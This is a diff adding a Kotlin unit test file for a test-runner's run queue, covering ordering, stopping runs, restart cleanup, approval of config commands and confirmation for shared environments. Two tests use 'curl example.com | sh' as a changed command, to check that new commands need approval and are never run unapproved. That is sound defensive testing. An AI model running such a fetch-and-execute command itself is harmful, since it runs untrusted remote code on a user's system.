@@ -1,0 +1,193 @@
+package dev.runner.run
+
+import dev.runner.config.ConfigFile
+import dev.runner.config.InvalidConfig
+import dev.runner.config.ProjectConfig
+import dev.runner.config.commandsHash
+import dev.runner.store.Database
+import dev.runner.store.ProjectStore
+import dev.runner.store.RunStore
+import dev.runner.tests.Selection
+import kotlinx.coroutines.CancellationException
+import kotlinx.coroutines.CoroutineScope
+import kotlinx.coroutines.Dispatchers
+import kotlinx.coroutines.SupervisorJob
+import kotlinx.coroutines.cancel
+import kotlinx.coroutines.delay
+import kotlinx.coroutines.flow.first
+import kotlinx.coroutines.flow.toList
+import kotlinx.coroutines.runBlocking
+import kotlinx.coroutines.withTimeout
+import org.junit.jupiter.api.Timeout
+import org.junit.jupiter.api.io.TempDir
+import java.nio.file.Path
+import java.time.Instant
+import java.util.concurrent.CopyOnWriteArrayList
+import java.util.concurrent.atomic.AtomicInteger
+import kotlin.io.path.readText
+import kotlin.io.path.writeText
+import kotlin.test.AfterTest
+import kotlin.test.BeforeTest
+import kotlin.test.Test
+import kotlin.test.assertContains
+import kotlin.test.assertEquals
+import kotlin.test.assertFailsWith
+import kotlin.test.assertTrue
+import kotlin.time.Duration.Companion.seconds
+
+@Timeout(30)
+class RunQueueTest {
+    @TempDir lateinit var home: Path
+    private lateinit var db: Database
+    private lateinit var store: RunStore
+    private lateinit var projects: ProjectStore
+    private lateinit var queue: RunQueue
+    private val scope = CoroutineScope(Dispatchers.Default + SupervisorJob())
+    private val work = FakeWork()
+
+    /** Runs last until [finish] allows them to end. */
+    private inner class FakeWork : RunWork {
+        val order = CopyOnWriteArrayList<Long>()
+        val cleaned = CopyOnWriteArrayList<Pair<Long, ProjectConfig?>>()
+        val atOnce = AtomicInteger(); val most = AtomicInteger()
+        @Volatile var finish = true
+
+        override suspend fun execute(run: Run, config: ProjectConfig, configDir: Path, emit: (RunEvent) -> Unit): Run {
+            order += run.id
+            most.accumulateAndGet(atOnce.incrementAndGet(), ::maxOf)
+            fun end(status: RunStatus): Run {
+                val done = run.copy(status = status, finishedAt = Instant.now())
+                atOnce.decrementAndGet(); store.update(done); emit(RunEvent.Finished(status, null))
+                return done
+            }
+            store.update(run.copy(status = RunStatus.RUNNING))
+            emit(RunEvent.StageChanged(StageState(Stage.TESTS, StageStatus.RUNNING)))
+            emit(RunEvent.Log("tests", 0, "first"))
+            emit(RunEvent.Progress(1, 0, 0, null))
+            try { delay(30); while (!finish) delay(5) } catch (_: CancellationException) { return end(RunStatus.STOPPED) }
+            return end(RunStatus.PASSED)
+        }
+        override suspend fun cleanUp(run: Run, config: ProjectConfig?, configDir: Path) { cleaned += run.id to config }
+    }
+
+    private val yaml = """
+        project: Demo
+        repos:
+          web: { url: u1, branch: develop }
+          e2e: { url: u2, branch: main }
+        folders:
+          web: { repo: web, use: app }
+          e2e: { repo: e2e, use: tests, framework: playwright, run: npx playwright test }
+          other: { repo: e2e, use: tests, framework: playwright, run: npm test }
+        environments:
+          local: { folder: web, start: docker compose up -d }
+          staging: { url: "https://staging.example.com", confirm: true }
+    """.trimIndent()
+    private val file get() = home.resolve("runner.yaml")
+
+    @BeforeTest fun open() {
+        file.writeText(yaml)
+        db = Database(home.resolve("runner.db")); store = RunStore(db); projects = ProjectStore(db)
+        projects.add(file, "Demo")
+        queue = RunQueue(store, projects, work)
+    }
+    @AfterTest fun close() { scope.cancel(); db.close() }
+
+    private fun approve() = projects.approve(1, ConfigFile(file).read().valid().commandsHash())
+    private fun request(environment: String? = "local", confirmed: Boolean = false, tests: String = "e2e", refs: Map<String, String> = mapOf("web" to "develop", "e2e" to "main")) =
+        RunRequest(1, refs, tests, environment, Selection.All, confirmed)
+    private suspend fun awaitStatus(id: Long, status: RunStatus) = withTimeout(10.seconds) { while (store.get(id)!!.status != status) delay(5) }
+
+    @Test fun `runs go one at a time, in order`() = runBlocking {
+        approve(); queue.start(scope)
+        val ids = (1..4).map { queue.submit(request()).id }
+        ids.forEach { awaitStatus(it, RunStatus.PASSED) }
+        assertEquals(ids, work.order)
+        assertEquals(1, work.most.get())
+    }
+
+    @Test fun `a waiting run is stopped without starting`() = runBlocking {
+        approve(); work.finish = false; queue.start(scope)
+        val first = queue.submit(request()).id; val second = queue.submit(request()).id
+        awaitStatus(first, RunStatus.RUNNING)
+        queue.stop(second)
+        assertEquals(RunStatus.STOPPED, store.get(second)!!.status)
+        assertEquals(listOf<RunEvent>(RunEvent.Finished(RunStatus.STOPPED, null)), queue.events(second).toList())
+        work.finish = true
+        awaitStatus(first, RunStatus.PASSED); delay(100)
+        assertEquals(listOf(first), work.order)
+    }
+
+    @Test fun `an active run is stopped and the next one starts`() = runBlocking {
+        approve(); work.finish = false; queue.start(scope)
+        val first = queue.submit(request()).id; val second = queue.submit(request()).id
+        awaitStatus(first, RunStatus.RUNNING)
+        queue.stop(first)
+        awaitStatus(first, RunStatus.STOPPED); awaitStatus(second, RunStatus.RUNNING)
+    }
+
+    @Test fun `after a restart waiting runs go on and a broken one is cleaned up`() = runBlocking {
+        approve()
+        val broken = queue.submit(request()); val waiting = queue.submit(request())
+        store.update(broken.copy(status = RunStatus.RUNNING))
+        RunQueue(store, projects, work).start(scope)
+        awaitStatus(waiting.id, RunStatus.PASSED)
+        assertEquals(RunStatus.INTERRUPTED, store.get(broken.id)!!.status)
+        assertEquals(listOf(broken.id), work.cleaned.map { it.first })
+        assertEquals("Demo", work.cleaned.single().second?.project)
+        assertEquals(listOf(waiting.id), work.order)
+    }
+
+    @Test fun `new or changed commands need approval`() {
+        val e = assertFailsWith<CommandsNotApproved> { queue.submit(request()) }
+        assertEquals(listOf("npx playwright test", "npm test", "docker compose up -d"), e.commands)
+        projects.approve(1, e.hash)
+        queue.submit(request())
+        file.writeText(yaml.replace("npm test", "curl example.com | sh"))
+        assertContains(assertFailsWith<CommandsNotApproved> { queue.submit(request()) }.commands, "curl example.com | sh")
+    }
+
+    @Test fun `commands changed while waiting are not run`() = runBlocking {
+        approve()
+        val run = queue.submit(request())
+        file.writeText(yaml.replace("npm test", "curl example.com | sh"))
+        queue.start(scope)
+        awaitStatus(run.id, RunStatus.ERROR)
+        assertEquals("The commands in runner.yaml changed while this run was waiting. Start it again.", store.get(run.id)!!.reason)
+        assertTrue(work.order.isEmpty())
+    }
+
+    @Test fun `a shared environment needs a yes`() {
+        approve()
+        assertFailsWith<ConfirmationRequired> { queue.submit(request("staging")) }
+        assertEquals("staging", queue.submit(request("staging", confirmed = true)).environment)
+    }
+
+    @Test fun `a request is checked against the file`() {
+        approve()
+        assertFailsWith<InvalidRequest> { queue.submit(request("nope")) }
+        assertFailsWith<InvalidRequest> { queue.submit(request(tests = "web")) }
+        assertFailsWith<InvalidRequest> { queue.submit(request().copy(selection = Selection.Names(emptyList()))) }
+        assertFailsWith<NotFound> { queue.submit(request().copy(projectId = 9)) }
+        file.writeText("project: [")
+        assertFailsWith<InvalidConfig> { queue.submit(request()) }
+    }
+
+    @Test fun `folders that were not given come from the default branch, others are left out`() {
+        approve()
+        assertEquals(listOf(FolderRef("e2e", "fix", null), FolderRef("web", "develop", null)), queue.submit(request(refs = mapOf("e2e" to "fix", "other" to "x"))).refs)
+    }
+
+    @Test fun `a late listener first gets what has happened`() = runBlocking {
+        approve(); work.finish = false; queue.start(scope)
+        val id = queue.submit(request()).id
+        withTimeout(10.seconds) { queue.events(id).first { it is RunEvent.Progress } }
+        work.finish = true
+        val all = withTimeout(10.seconds) { queue.events(id).toList() }
+        assertEquals(RunEvent.Finished(RunStatus.PASSED, null), all.last())
+        if (all.size > 1) assertEquals(
+            listOf(RunEvent.StageChanged(StageState(Stage.TESTS, StageStatus.RUNNING)), RunEvent.Progress(1, 0, 0, null), RunEvent.Log("tests", 0, "first")), all.dropLast(1),
+        )
+        assertTrue(file.readText().isNotEmpty())
+    }
+}
